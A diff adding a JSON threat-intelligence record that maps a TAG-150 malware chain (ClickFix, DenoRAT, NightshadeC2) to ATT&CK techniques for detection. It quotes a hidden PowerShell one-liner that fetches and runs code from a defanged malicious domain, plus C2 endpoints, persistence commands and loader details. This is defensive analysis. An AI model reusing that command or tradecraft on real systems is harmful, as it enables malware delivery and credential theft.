@@ -1,0 +1,104 @@
+{
+  "behavioral_observables": [
+    {
+      "technique_id": "T1204.002",
+      "observable": "User is socially engineered via ClickFix lure to paste and execute a PowerShell one-liner in the Windows Run dialog (Win+R) that downloads and runs an MSI from a malicious domain (e.g., columbnezhjdq.com).",
+      "source_context": "ClickFix-style command: powershell.exe -WindowStyle Hidden -Command \"iex (wget -UseBasicParsing 'hxxps://cktdpnuwztdn[.]columbnezhjdq[.]com')\". Observed in Finance customer environment June 2026."
+    },
+    {
+      "technique_id": "T1059.001",
+      "observable": "PowerShell stages set ExecutionPolicy RemoteSigned, install Scoop/winget if missing, install Deno runtime, write and execute Griffin20.ps1, later use Set-ItemProperty for Run key, and execute C2-supplied PowerShell tasks (exec-ps) that download Python payloads.",
+      "source_context": "Griffin20.ps1 (SHA256: 4ac3e1ecd2c4745f2e846ec7655b92234ee92068bffc7690c3f0184dc25c71da) is AI-generated and written by MSI. Persistence PowerShell command creates HKCU Run value '1330705b'."
+    },
+    {
+      "technique_id": "T1218.007",
+      "observable": "MSI installer is downloaded via the initial PowerShell cradle and executed, writing Griffin20.ps1 to disk and launching it.",
+      "source_context": "MSI begins the infection process leading to Deno installation and DinDoor."
+    },
+    {
+      "technique_id": "T1547.001",
+      "observable": "Persistence via HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run value named '1330705b' whose data is 'conhost.exe --headless \"<path>\\deno.exe\" -A \"<AppData\\Roaming>\\1330705b.js\"'. The .js is DinDoor fetched from C2.",
+      "source_context": "Established by DenoRAT stager (launcher-2) after writing the script to disk."
+    },
+    {
+      "technique_id": "T1059.007",
+      "observable": "Deno.exe is installed (via winget or Scoop into %USERPROFILE%\\scoop\\apps\\deno\\current\\) and invoked with -A (allow-all) to eval remote JS (DinDoor), which then loads further Deno-JS stages including the full DenoRAT (>10k lines, Obfuscator.io, FFI to kernel32/user32).",
+      "source_context": "DinDoor is a tiny eval-loop fetching launcher-2 from webstizkgao.com. DenoRAT uses Deno FFI for low-level Windows API calls."
+    },
+    {
+      "technique_id": "T1071.001",
+      "observable": "HTTP GET/POST to C2 endpoints /health, /user (POST with hard-coded JWT containing buildId, userId, accessTokenHash), /message-event (GET for tasks, POST for exfil). JWT fields include buildNote 'LearnV7msi', buildType 'msi-v2'. C2 domain webstizkgao.com; NightshadeC2 uses smallsmokik.com dead-drop.",
+      "source_context": "DenoRAT stager and main communicate over HTTP with JWT authorization. Observed registration includes username/hostname."
+    },
+    {
+      "technique_id": "T1105",
+      "observable": "Multiple remote fetches: initial MSI/PowerShell, DinDoor JS via deno run -A, DenoRAT stager/main via C2 /user and /message-event, Python install.pyc and encrypted container via C2 task, NightshadeC2 payload.",
+      "source_context": "DenoRAT acts as loader receiving ps-exec task that delivers PowerShell to download Python archive + install.pyc."
+    },
+    {
+      "technique_id": "T1055.001",
+      "observable": "DenoRAT capability to enumerate browser processes (chrome.exe, msedge.exe, etc.), terminate them, create suspended process, inject C2-supplied DLL via VirtualAllocEx/WriteProcessMemory/VirtualProtectEx/CreateRemoteThread (ChromElevator Bootstrap export) to bypass Chromium App-Bound Encryption. Skips if ESET present.",
+      "source_context": "Documented as present but not observed in this incident (NightshadeC2 handles ABE natively). Explicitly mapped to T1055.001 by source."
+    },
+    {
+      "technique_id": "T1555.003",
+      "observable": "Stealer module targets Chromium/Gecko browser data (cookies, credentials, credit cards), password managers and MFA extensions by ID (Bitwarden, 1Password, MetaMask, etc. — full list of ~50 extensions), crypto wallets, Telegram/Discord tokens. NightshadeC2 performs ABE decryption itself.",
+      "source_context": "DenoRAT 'stealer' task and NightshadeC2 as final payload both collect browser secrets."
+    },
+    {
+      "technique_id": "T1620",
+      "observable": "Python stage (install.pyc) downloads encrypted container '7sjVtn0zPVjMZzkxZ.MOa', decrypts AES-256-CBC with key=SHA-256(\"MoscauHighSmoke\"), allocates RW memory, copies x64 reflective PE loader shellcode, changes to RX, invokes it. Shellcode maps NightshadeC2 PE, fixes IAT via DJB2 hashes, patches PEB ImageBaseAddress and LDR entry, jumps to entrypoint — all in-memory inside the Python process.",
+      "source_context": "Final stage after DenoRAT receives exec-ps task. Multiple SHA256s provided for loader components and final NightshadeC2 (c1e0a0543b12c64726f8bb36389010d7f35e57993a22ce5b73c56b9cc2a87a00)."
+    },
+    {
+      "technique_id": "T1005",
+      "observable": "DenoRAT tasks collect sysinfo (incl. AV paths), screenshots (base64 JPEG via GDI), drive/file enumeration, file download/upload/delete, PTY interactive shells, VNC desktop streaming with input injection.",
+      "source_context": "Full task table includes exec, exec-ps, sysinfo, stealer, screenshot, exec-sc, pty-*, vnc-*, fs-*."
+    },
+    {
+      "technique_id": "T1082",
+      "observable": "sysinfo task enumerates specific AV product directories (Windows Defender, Kaspersky, ESET, CrowdStrike, SentinelOne, Carbon Black, etc.) to report installed security products.",
+      "source_context": "Hard-coded path list checked during host information collection."
+    },
+    {
+      "technique_id": "T1057",
+      "observable": "Process enumeration via CreateToolhelp32Snapshot / Process32First looking for specific browser process names prior to termination and injection for ABE bypass.",
+      "source_context": "Part of Chromium ABE bypass capability in DenoRAT."
+    },
+    {
+      "technique_id": "T1113",
+      "observable": "Screenshot capture of desktop as base64-encoded JPEG using user32/gdi32 APIs, returned via C2.",
+      "source_context": "DenoRAT 'screenshot' task."
+    },
+    {
+      "technique_id": "T1059.006",
+      "observable": "PowerShell downloads and executes a self-contained Python 3.13.0 archive + precompiled install.pyc which then performs the reflective load of NightshadeC2.",
+      "source_context": "Triggered by DenoRAT C2 task of type exec-ps / ps-exec."
+    }
+  ],
+  "data_sources": [
+    "process_creation",
+    "command_line",
+    "registry",
+    "network_flow",
+    "http_logs",
+    "file_creation",
+    "module_load",
+    "script_block_logging",
+    "dns",
+    "edr_process",
+    "browser_history_artifacts"
+  ],
+  "asset_classes": [
+    "windows_endpoints",
+    "user_workstations",
+    "browsers",
+    "identity_systems"
+  ],
+  "affected_products": null,
+  "adversary_context": "TAG-150 (also associated with CastleLoader / CastleRAT / NightshadeC2 / GrayBravo in other reporting) has been active since at least March 2025. The group evolves tradecraft by chaining Deno-based loaders/RATs (DinDoor, DenoRAT) that ultimately stage NightshadeC2. Heavy use of AI-generated PowerShell, legitimate package managers (Scoop/winget) for Deno install, JWT-tracked campaigns, and in-memory reflective loading. Targets appear opportunistic/finance-adjacent in the observed incident; broader MaaS-like distribution via ClickFix and trojanized software noted in related reporting.",
+  "extrapolation_flags": [
+    "ABE DLL injection capability of DenoRAT was not observed in this specific incident (NightshadeC2 handled ABE); included because source documents the code path.",
+    "Full NightshadeC2 C2 protocol details limited in this article; some context drawn from prior eSentire NightshadeC2 reporting for capability list only where explicitly linked."
+  ]
+}
